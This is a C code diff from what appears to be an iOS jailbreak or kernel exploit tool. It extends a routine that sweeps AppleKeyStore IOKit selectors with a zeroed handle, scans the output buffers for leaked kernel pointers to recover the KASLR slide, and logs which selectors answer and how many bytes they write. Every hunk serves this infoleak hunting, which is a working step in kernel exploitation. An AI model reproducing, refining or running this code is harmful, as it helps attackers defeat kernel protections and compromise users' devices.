@@ -209,6 +209,15 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
         memcpy(&v, outbuf + i, 8);
         if (looks_like_kptr(v)) found++;
     }
+    // Actual output length, capped: the driver's copyout may leave
+    // outsz larger than the bytes actually touched (fill byte scan
+    // decides what really changed).
+    if (nonfill_out && *nonfill_out) {
+        uint32_t used = 0;
+        for (int i = AKS_OUTBUF_SZ - 1; i >= 0; i--)
+            if (outbuf[i] != AKS_FILL_BYTE) { used = (uint32_t)(i + 1); break; }
+        if (used) *nonfill_out = used;   // reuse the slot: last touched byte
+    }
     if (slide_out && found && !*slide_out) {
         // First kptr's low 12 bits rarely match a known static offset, so
         // a slide from a single pointer is unreliable. Just surface the
@@ -224,21 +233,50 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
 // all-zero ACM handle. Pure read: worst case every selector rejects.
 // Every selector's kern_return and fill-change count are tallied so the
 // log can tell "rejected" from "call never delivered".
-static void aks_tally(struct jb_aks_info *info, uint32_t kr, uint32_t nf)
+// v16: also record WHICH selectors answered KERN_SUCCESS (kr ok) and
+// what the actual "other" codes were, so `kr ok=2` is not a dead end.
+struct aks_selrec {
+    uint32_t sel;
+    uint32_t kr;
+    uint32_t used;   // last byte actually touched, or 0
+};
+#define AKS_OKREC_MAX 32
+#define AKS_OTHER_MAX 16
+
+static struct aks_selrec g_okrec[AKS_OKREC_MAX];
+static uint32_t g_okcnt;
+static struct aks_selrec g_other[AKS_OTHER_MAX];
+static uint32_t g_othercnt;
+
+static void aks_tally(struct jb_aks_info *info, uint32_t sel, uint32_t kr,
+                      uint32_t nf)
 {
     // group by code: 0 = success (something answered), 5 = KERN_FAILURE,
     // 4 = invalid argument, 0xe00002xx = IOKit errors.
-    if (kr == 0) info->kr_ok++;
-    else if (kr == 0xe00002c7 || kr == 0xe00002e2 ||
-             kr == 0xe00002c2 || kr == 0xe00002c3)
+    if (kr == 0) {
+        info->kr_ok++;
+        if (g_okcnt < AKS_OKREC_MAX) {
+            g_okrec[g_okcnt].sel = sel;
+            g_okrec[g_okcnt].kr = kr;
+            g_okrec[g_okcnt].used = nf;
+            g_okcnt++;
+        }
+    } else if (kr == 0xe00002c7 || kr == 0xe00002e2 ||
+               kr == 0xe00002c2 || kr == 0xe00002c3) {
         info->kr_iokit++;
-    else if (kr == 5)
+    } else if (kr == 5) {
         info->kr_fail++;
-    else
+    } else {
         info->kr_other++;
+        if (g_othercnt < AKS_OTHER_MAX) {
+            g_other[g_othercnt].sel = sel;
+            g_other[g_othercnt].kr = kr;
+            g_other[g_othercnt].used = nf;
+            g_othercnt++;
+        }
+    }
     if (nf) info->sel_changed++;
     info->kr_last = kr;
-    if (info->outsz_max < AKS_OUTBUF_SZ) info->outsz_max = AKS_OUTBUF_SZ;
 }
 
 static int aks_sweep_zero(struct jb_aks_info *info)
@@ -254,6 +292,8 @@ static int aks_sweep_zero(struct jb_aks_info *info)
         return -5;
     }
 
+    g_okcnt = 0;
+    g_othercnt = 0;
     static const uint8_t zero_handle[16] = {0};
     info->conn = (uint32_t)conn;
     for (uint32_t sel = 1; sel <= 163; sel++) {
@@ -261,14 +301,23 @@ static int aks_sweep_zero(struct jb_aks_info *info)
         uint32_t krn = 0, nf = 0;
         int n = aks_probe_selector(conn, zero_handle, sel, &slide,
                                    &krn, &nf);
-        aks_tally(info, krn, nf);
+        aks_tally(info, sel, krn, nf);
         if (n > 0) {
             info->kptrs += (uint32_t)n;
-            info->outsz = AKS_OUTBUF_SZ;
+            info->outsz = nf;   // last touched byte for the leaking one
             if (!info->first_sel) info->first_sel = sel;
         }
         if (info->kptrs && slide) break;
     }
+    // copy the records into the info struct
+    if (g_okcnt > AKS_OKREC_MAX) g_okcnt = AKS_OKREC_MAX;
+    if (g_othercnt > AKS_OTHER_MAX) g_othercnt = AKS_OTHER_MAX;
+    info->okcnt = g_okcnt;
+    info->othercnt = g_othercnt;
+    for (uint32_t i = 0; i < g_okcnt; i++)
+        info->okrec[i] = g_okrec[i];
+    for (uint32_t i = 0; i < g_othercnt; i++)
+        info->other[i] = g_other[i];
     info->probe_kr = info->kr_last;
     g_iosvc_close(conn);
     return 0;
